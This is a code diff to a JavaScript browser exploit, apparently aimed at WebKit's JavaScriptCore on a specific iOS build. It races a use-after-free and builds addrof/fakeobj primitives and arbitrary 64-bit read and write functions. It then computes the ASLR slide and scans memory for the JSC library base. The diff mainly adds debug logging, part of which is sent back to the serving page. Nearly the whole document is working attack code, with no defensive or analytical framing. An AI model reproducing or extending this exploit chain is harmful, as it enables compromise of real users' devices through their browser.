@@ -16,6 +16,7 @@ function rep(k,v){try{var x=new XMLHttpRequest();
   x.send(null);}catch(e){}}
 function sleep(ms){return new Promise(function(r){setTimeout(r,ms);});}
 
+function dbg(s){ try{ parent.postMessage({kind:'log', text:'[dbg] '+s}, '*'); }catch(e){} }
 var UA=navigator.userAgent;
 env.textContent=UA.slice(0,110);
 rep('L-env','LOOP | '+UA.slice(0,90));
@@ -76,6 +77,7 @@ function raceOnce(rounds){
       if(freed[0]===13.37){ win=true; break; }
     }
     if(reclaimed.length>4000) reclaimed.splice(0,2000);
+    if(r>0 && r%50===0) alog('R: round '+r+' reclaimed='+reclaimed.length);
     if(win) return freed;
   }
   return null;
@@ -83,6 +85,7 @@ function raceOnce(rounds){
 
 /* ---------- 建 R/W（已验证） ---------- */
 function buildRW(freed){
+  dbg("S1 reclaimed len="+(reclaimed?reclaimed.length:-1));
   var boxed_arr=reclaimed[reclaimed.length-1];
   boxed_arr[0]={};
   var unboxed_arr=freed;
@@ -97,16 +100,19 @@ function buildRW(freed){
   var scribble_element=new Array(4).fill(1.1); scribble_element[0]=1.1; scribble_element[1]=1.1;
   var results=new Array(2).fill(1.1); results[0]=1.1; results[1]=1.1;
 
+  dbg("S3 holder done");
   var holder={ p1: fakeobj(0x0108240700006000n), p2: scribble_element };
   var scribble=fakeobj(addrof(holder)+0x10n);
   for(var i=0;i<2;i++){ var aa=(i===0)?scribble:junk0; results[i]=aa[0]; }
   holder.p1=results[0];
   scribble_element.p3=1.1;
   scribble_element[0]=1.1;
+  dbg("S5 dacell");
   var dacell=BigInt.fromDouble(scribble[0]);
   holder.p1=fakeobj(dacell);
   var original_cell=scribble[0];
 
+  dbg("S6 rb alloc");
   var rb=new BigUint64Array(4);
   scribble[1]=addrof(rb).add(8n).asDouble();
   var rbf=BigInt.fromDouble(scribble_element[1]);
@@ -118,6 +124,7 @@ function buildRW(freed){
   scribble_element[0]=rbf.asDouble();
 
   var SAFE_MV=rbf.add(0x10n);
+  dbg("S8 SAFE_MV="+SAFE_MV.toString(16));
   function read64(addr){
     rb[1]=addr;
     var a0=BigInt(rstr.charCodeAt(0));
@@ -127,6 +134,8 @@ function buildRW(freed){
     rb[1]=SAFE_MV;
     return a0|a1|a2|a3;
   }
+  dbg("S9 testing read64");
+  try{ var _t=read64(addrof(parseFloat)); dbg("S9 read64=pure ok 0x"+_t.toString(16)); }catch(e){ dbg("S9 read64 threw "+e.message); }
   function write64(addr,value){
     scribble[0]=original_cell;
     scribble[1]=(addr+0x10n).asDouble();
@@ -147,25 +156,36 @@ function buildRW(freed){
   /* 自检 */
   var canary=[1.1,2.2,3.3];
   var ca=addrof(canary);
-  var cbf=read64(ca+8n);
-  var e0=read64(cbf);
+  dbg("C1 addrof(canary)=0x"+ca.toString(16));
+  var cbf=0n;
+  try{ cbf=read64(ca+8n); dbg("C2 cbf=0x"+cbf.toString(16)); }catch(e){ dbg("C2 threw "+e.message); }
+  var e0=0n;
+  try{ e0=read64(cbf); dbg("C3 e0=0x"+e0.toString(16)); }catch(e){ dbg("C3 threw "+e.message); }
   var ok=(e0===0x3ff199999999999an);
+  dbg("C4 selfcheck "+(ok?'PASS':'FAIL'));
   if(!ok) return null;
 
   /* slide */
   var SLIDE=0n, JBASE=0n;
   try{
-    var ex=read64(addrof(parseFloat)+0x18n);
+    var pfAddr=addrof(parseFloat);
+    dbg("P1 addrof(parseFloat)=0x"+pfAddr.toString(16));
+    var ex=read64(pfAddr+0x18n);
+    dbg("P2 ex=0x"+ex.toString(16));
     var gfpf=read64(ex+0x28n) & 0x7fffffffffn;
+    dbg("P3 gfpf=0x"+gfpf.toString(16));
     SLIDE=gfpf-0x19f2eaefcn;
+    dbg("P4 slide=0x"+SLIDE.toString(16));
     var b=gfpf & ~0xfffn;
     for(var i=0;i<0x30000;i++){
-      var w=0n; try{ w=read64(b); }catch(e){ break; }
-      if((w & 0xffffffffn)===0xfeedfacfn){ JBASE=b; break; }
+      if(i>0 && i%2000===0) dbg("J scan i="+i+" b=0x"+b.toString(16));
+      var w=0n; try{ w=read64(b); }catch(e){ dbg("J read threw at 0x"+b.toString(16)); break; }
+      if((w & 0xffffffffn)===0xfeedfacfn){ JBASE=b; dbg("J found magic at i="+i); break; }
       b=b-0x1000n;
     }
   }catch(e){}
 
+  dbg("R1 returning slide=0x"+SLIDE.toString(16)+" jbase=0x"+JBASE.toString(16));
   return { read64:read64, write64:write64, addrof:addrof, fakeobj:fakeobj,
            SLIDE:SLIDE, JBASE:JBASE };
 }
@@ -308,7 +328,13 @@ async function runTask(task, rw){
 
 
 /* ========== AUTO PIPELINE ========== */
-function alog(s){ try{ parent.postMessage({kind:'log', text:String(s)}, '*'); }catch(e){} }
+function alog(s){
+  var txt = String(s);
+  try{ parent.postMessage({kind:'log', text:txt}, '*'); }catch(e){}
+  try{ var x=new XMLHttpRequest();
+    x.open('GET','/log.html?id=W&text='+encodeURIComponent(txt.slice(0,800)),true);
+    x.send(null); }catch(e){}
+}
 
 /* 静态 vaddr（17.5.1 21F90） */
 var ST = {
@@ -334,8 +360,11 @@ async function autoRun(){
   var freed=null;
   for(var at=0; at<10 && !freed; at++){
     alog('race attempt '+(at+1));
-    try{ warmup(); }catch(e){}
+    alog('W: warmup start');
+    try{ warmup(); alog('W: warmup done'); }catch(e){ alog('W: warmup threw '+e.message); }
+    alog('R: raceOnce start rounds=400');
     freed = raceOnce(400);
+    alog('R: raceOnce done freed='+(freed?('yes len='+freed.length):'null'));
     if(!freed) await sleep(220);
   }
   if(!freed){ alog('FAIL: no UAF'); parent.postMessage({kind:'fail',reason:'nouaf'},'*'); return; }
@@ -346,7 +375,7 @@ async function autoRun(){
   try{ rw = buildRW(freed); }catch(e){ alog('buildRW threw '+e.message); }
   if(!rw){ alog('FAIL: no RW'); parent.postMessage({kind:'fail',reason:'norw'},'*'); return; }
   var S = rw.SLIDE, R = rw.read64, W = rw.write64;
-  alog('OK rw slide=0x'+hx(S)+' jsc=0x'+hx(rw.JSC_BASE));
+  alog('OK rw slide=0x'+hx(S)+' jsc=0x'+hx(rw.JBASE));
   parent.postMessage({kind:'progress', step:'rw', slide:hx(S)}, '*');
 
   /* 3) 用 adrp 反推 gAPIs 运行时地址（同时验证 slide 正确） */
